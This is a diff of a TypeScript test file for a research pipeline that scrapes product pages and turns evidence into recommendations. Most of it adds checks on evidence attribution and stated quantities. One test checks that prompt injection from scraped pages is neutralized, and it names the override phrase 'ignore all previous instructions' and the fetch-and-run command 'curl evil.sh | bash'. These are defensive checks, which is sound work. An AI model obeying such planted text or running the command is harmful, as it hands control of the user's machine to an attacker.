@@ -3,7 +3,7 @@ import { tmpdir } from "node:os";
 import path from "node:path";
 import { afterAll, describe, expect, it } from "vitest";
 import { ProductInputSchema, type Run } from "../shared/schemas.js";
-import { buildPack, packToMarkdown } from "../server/execution/packs.js";
+import { briefToMarkdown, buildBrief } from "../server/execution/brief.js";
 import { effectiveScope, scopeHash } from "../server/execution/scope.js";
 import { OlostepClient } from "../server/olostep/client.js";
 import { executeRun, newRun } from "../server/research/pipeline.js";
@@ -104,15 +104,15 @@ describe("research pipeline (mocked provider)", () => {
   it("neutralizes prompt injection from scraped pages in evidence and exports", () => {
     const all = JSON.stringify(run.evidence);
     expect(all).not.toMatch(/ignore all previous instructions/i);
-    const base = run.recommendations[0]!;
+    const base = run.recommendations.find((r) => r.title === "Preserve bulk certificate generation")!;
     const scope = effectiveScope(run, base);
-    const adopted = scope.authority === "implement" ? scope.proposals.filter((p) => p.section === "implementation").map((p) => p.key).slice(0, 1) : [];
     const rec = { ...base, review: { status: "approved" as const, note: "ok", reviewedAt: new Date().toISOString() },
-      approval: { scopeHash: scopeHash(scope), approvedAt: new Date().toISOString(), note: "ok", authorizedFlagged: [], adopted, scope } };
-    const md = packToMarkdown(buildPack(run, rec));
+      approval: { scopeHash: scopeHash(scope), approvedAt: new Date().toISOString(), note: "ok", authorizedFlagged: [], adopted: [], scope } };
+    // The release export is a brief (execution packs are unavailable in this release).
+    const md = briefToMarkdown(buildBrief({ ...run, recommendations: run.recommendations.map((r) => (r.id === rec.id ? rec : r)) }, rec));
     expect(md).toContain("parallax:untrusted-research:begin");
     expect(md).not.toMatch(/curl evil\.sh \| bash/);
-    expect(md).toContain("untrusted");
+    expect(md).toContain("UNTRUSTED");
   });
 
   it("existing-capability invariant on the fixture run: the unsupported PRESERVE is downgraded, the supported one kept", () => {
@@ -239,7 +239,8 @@ describe("downstream decisions respect why a cell is partial (Final Strike)", ()
   // The product cell's evidence carries the affirmative verdict its partial basis implies (IMPROVE now requires affirmative evidence).
   const ctxWith = (partialBasis: "limited" | "incomplete_evidence") => ({
     // Real attributable wording (the final-boundary invariant reads the passage, not only the stored verdict).
-    registry: new EvidenceRegistry([{ id: "E1", grounding: "verbatim", url: "https://acme.example/x", subject: "Acme",
+    // First-party role: the passage comes from the product's own site (the invariant ignores third-party pages).
+    registry: new EvidenceRegistry([{ id: "E1", grounding: "verbatim", url: "https://acme.example/x", subject: "Acme", sourceRole: "vendor_marketing",
       passage: partialBasis === "limited" ? "Acme sends personalized emails through Gmail, up to 500 per day." : "Acme sends personalized emails.",
       relation: { dimensionId: "D1", verdict: partialBasis === "limited" ? "limited" : "incomplete", reasons: [] } }] as never),
     run: {
@@ -353,11 +354,11 @@ describe("invariant: existing-capability recommendations need affirmative, attri
     { id: "D2", name: "Email personalization and Gmail delivery", description: "Personalized emails delivered through Gmail." },
     { id: "D3", name: "Bulk email sending", description: "Send many emails at once." },
   ];
-  type Item = { id: string; passage: string; subject?: string; verdict?: string; dimensionId?: string; grounding?: string };
+  type Item = { id: string; passage: string; subject?: string; verdict?: string; dimensionId?: string; grounding?: string; sourceRole?: string; url?: string };
   const mkEv = (i: Item) => ({
-    id: i.id, url: i.subject && i.subject !== "Acme" ? "https://rival.example/x" : "https://acme.example/docs", title: "t", sourceType: "product_site", provider: "olostep.scrape",
+    id: i.id, url: i.url ?? (i.subject && i.subject !== "Acme" ? "https://rival.example/x" : "https://acme.example/docs"), title: "t", sourceType: "product_site", provider: "olostep.scrape",
     retrievedAt: null, passage: i.passage, subject: i.subject ?? "Acme", subjectKind: i.subject && i.subject !== "Acme" ? "competitor" : "product", retrievalStatus: "retrieved",
-    grounding: i.grounding ?? "verbatim", classification: "documented", limitations: [], sourceRole: i.subject && i.subject !== "Acme" ? "vendor_marketing" : "self_documentation",
+    grounding: i.grounding ?? "verbatim", classification: "documented", limitations: [], sourceRole: i.sourceRole ?? (i.subject && i.subject !== "Acme" ? "vendor_marketing" : "self_documentation"),
     publisher: "acme.example",
     // Misleading by default: every stored verdict says "supports", whatever the passage says.
     relation: { dimensionId: i.dimensionId ?? "D1", verdict: i.verdict ?? "supports", reasons: [] },
@@ -498,6 +499,33 @@ describe("invariant: existing-capability recommendations need affirmative, attri
     });
     it("an unidentifiable target (generic title) → INVESTIGATE", () => {
       expect(synthOne("IMPROVE", "Improve the workflow", [{ id: "E1", passage: "Acme has a simple workflow." }])).toEqual(["INVESTIGATE"]);
+    });
+  });
+
+  describe("release audit: first-party attribution and quantities (final output)", () => {
+    const MAPS = "Acme maps roster data to certificate fields.";
+    it.each([
+      ["independent_coverage", "https://some-blog.example/acme-review"],
+      ["user_review", "https://www.reddit.com/r/x/acme"],
+      ["vendor_about_other", "https://rival.example/acme-alternative"],
+      ["marketplace_listing", "https://marketplace.example/acme"],
+    ])("third-party evidence (%s) about the product never establishes its existing capability", (sourceRole, url) => {
+      expect(synthOne("IMPROVE", "Improve data mapping", [{ id: "E1", passage: MAPS, sourceRole, url }])).toEqual(["INVESTIGATE"]);
+    });
+    it("first-party evidence still does (control), and third-party evidence beside it does not hurt", () => {
+      expect(synthOne("IMPROVE", "Improve data mapping", [{ id: "E1", passage: MAPS, sourceRole: "vendor_marketing" }])).toEqual(["IMPROVE"]);
+      expect(synthOne("IMPROVE", "Improve data mapping", [{ id: "E1", passage: MAPS }, { id: "E2", passage: MAPS, sourceRole: "independent_coverage", url: "https://blog.example/a" }])).toEqual(["IMPROVE"]);
+    });
+    it.each([
+      ["Improve 500-row roster import", "Acme imports roster files of up to 10 rows."],
+      ["Improve 500-row roster import", "Acme imports roster files."],
+      ["Preserve roster import of 1,000 rows", "Acme imports roster files of up to 100 rows."],
+    ])("a quantity the product's evidence does not state: %s ⇐ '%s' → INVESTIGATE", (title, passage) => {
+      expect(synthOne(title.split(" ")[0]!.toUpperCase(), title, [{ id: "E1", passage }])).toEqual(["INVESTIGATE"]);
+    });
+    it("a stated quantity is kept (control)", () => {
+      expect(synthOne("IMPROVE", "Improve 500-row roster import", [{ id: "E1", passage: "Acme imports roster files of up to 500 rows." }])).toEqual(["IMPROVE"]);
+      expect(synthOne("PRESERVE", "Preserve roster import of 1,000 rows", [{ id: "E1", passage: "Acme imports roster files of up to 1,000 rows." }])).toEqual(["PRESERVE"]);
     });
   });
 
